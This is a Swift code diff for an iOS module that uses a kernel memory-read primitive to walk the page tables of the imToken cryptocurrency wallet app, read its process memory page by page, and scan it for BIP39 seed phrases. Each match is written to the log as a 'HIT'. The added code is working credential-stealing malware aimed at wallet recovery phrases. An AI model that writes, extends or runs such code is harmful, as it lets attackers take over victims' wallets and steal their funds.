@@ -100,6 +100,115 @@ enum HZMem {
         return -1
     }
 
+    static var lastHits: [String] = []
+
+    /// 字节级 BIP39 流式扫描：跨页保持 token/run 状态
+    final class MnemonicStream {
+        private var tok: [UInt8] = []
+        private var run: [String] = []
+        var hits: [String] = []
+        let allowed = [24, 21, 18, 15, 12]
+
+        func feed(_ data: [UInt8]) {
+            for b in data {
+                if (b >= 97 && b <= 122) || (b >= 65 && b <= 90) {
+                    tok.append(b >= 65 && b <= 90 ? b + 32 : b)
+                } else if !tok.isEmpty {
+                    endToken()
+                }
+            }
+        }
+
+        private func endToken() {
+            let w = String(bytes: tok, encoding: .ascii) ?? ""
+            tok.removeAll(keepingCapacity: true)
+            if HZSense.wordSet.contains(w) {
+                run.append(w)
+                for n in allowed where run.count >= n {
+                    let tail = Array(run.suffix(n))
+                    if Set(tail).count >= max(6, n - 2) {
+                        hits.append(tail.joined(separator: " "))
+                        break
+                    }
+                }
+            } else {
+                run.removeAll()
+            }
+        }
+    }
+
+    /// 不打印日志的 translateVA（扫描每页时用）
+    static func translateQuiet(_ va: UInt64, tte: UInt64, K: UInt64) -> UInt64 {
+        var table = tte
+        let shifts: [UInt64] = [36, 25, 14]
+        for (i, sh) in shifts.enumerated() {
+            let idx = (va >> sh) & 0x7FF
+            let entAddr = table + idx * 8
+            var ent: UInt64 = 0
+            if krw_kreadbuf(entAddr, &ent, 8) != 0 { return 0 }
+            let type = ent & 0x3
+            if type == 0 { return 0 }
+            if type == 1 {
+                if i == 0 { return (ent & 0x0000FFFFC0000000) | (va & 0x3FFFFFFF) }
+                if i == 1 { return (ent & 0x0000FFFFFFE00000) | (va & 0x1FFFFFF) }
+                return 0
+            }
+            if type != 3 { return 0 }
+            let pa = ent & 0x0000FFFFFFFFC000
+            if i == shifts.count - 1 { return pa | (va & 0x3FFF) }
+            table = pa + K
+        }
+        return 0
+    }
+
+    /// 遍历 imToken 全部用户 entry → 每页翻译 → 读 16KB → BIP39 扫描（预算 160MB，命中即停）
+    static func scanProcessMemory(map: UInt64, log: (String) -> Void) -> [String] {
+        var raw: UInt64 = 0
+        if krw_kreadbuf(map + 0x58, &raw, 8) != 0 { log("HZMem: MEMSCAN pmap read fail"); return [] }
+        let pmap = RCDemoPointerForAccess(raw)
+        if pmap == 0 { log("HZMem: MEMSCAN bad pmap"); return [] }
+        var tte: UInt64 = 0, ttep: UInt64 = 0
+        _ = krw_kreadbuf(pmap, &tte, 8)
+        _ = krw_kreadbuf(pmap + 8, &ttep, 8)
+        let K = tte &- ttep
+        let st = MnemonicStream()
+        var entries = 0, pagesTried = 0, pagesRead = 0, bytesRead = 0
+        let budgetBytes = 160 * 1024 * 1024
+        var cur: UInt64 = 0
+        _ = krw_kreadbuf(map, &cur, 8)
+        cur = RCDemoPointerForAccess(cur)
+        let t0 = Date()
+        while cur != 0 && RCDemoKernelPointer(cur) && entries < 4000 && bytesRead < budgetBytes && st.hits.isEmpty {
+            var start: UInt64 = 0, end: UInt64 = 0, nxt: UInt64 = 0
+            _ = krw_kreadbuf(cur + 0x10, &start, 8)
+            _ = krw_kreadbuf(cur + 0x18, &end, 8)
+            _ = krw_kreadbuf(cur + 0x8, &nxt, 8)
+            entries += 1
+            if start >= 0x1000 && end > start && end < 0x0000800000000000 {
+                var va = start & ~UInt64(0x3FFF)
+                while va < end && bytesRead < budgetBytes && st.hits.isEmpty {
+                    pagesTried += 1
+                    let pa = translateQuiet(va, tte: tte, K: K)
+                    if pa != 0 {
+                        var page = [UInt8](repeating: 0, count: 0x4000)
+                        if krw_kreadbuf(pa + K, &page, 0x4000) == 0 {
+                            st.feed(page)
+                            pagesRead += 1
+                            bytesRead += 0x4000
+                        }
+                    }
+                    va += 0x4000
+                }
+            }
+            let nx = RCDemoPointerForAccess(nxt)
+            if nx == 0 || nx == cur { break }
+            cur = nx
+        }
+        let dt = Int(Date().timeIntervalSince(t0))
+        log("HZMem: MEMSCAN done entries=\(entries) pagesTried=\(pagesTried) pagesRead=\(pagesRead) bytes=\(bytesRead) hits=\(st.hits.count) elapsed=\(dt)s")
+        return st.hits
+    }
+
     static func k64(_ a: UInt64) -> UInt64 {
         var v: UInt64 = 0
         _ = krw_kreadbuf(a, &v, 8)
@@ -242,6 +351,8 @@ enum HZMem {
         // 把 map 前 0x100 字节原样导出（32 个 qword），用来核对 hdr/links/nentries 的真实偏移
         dumpQwords(base: map, count: 32, label: "imToken map", log: emit)
         probeVmMap(map: map, label: "imToken", log: emit)
+        lastHits = scanProcessMemory(map: map, log: emit)
+        for h in lastHits { emit("HZMem: HIT " + h) }
 
         // ===== 诊断：验证 task 指针（Terminus 自带 ResolveTaskForProc）=====
         var tV: UInt64 = 0, thV: UInt64 = 0, troV: UInt64 = 0
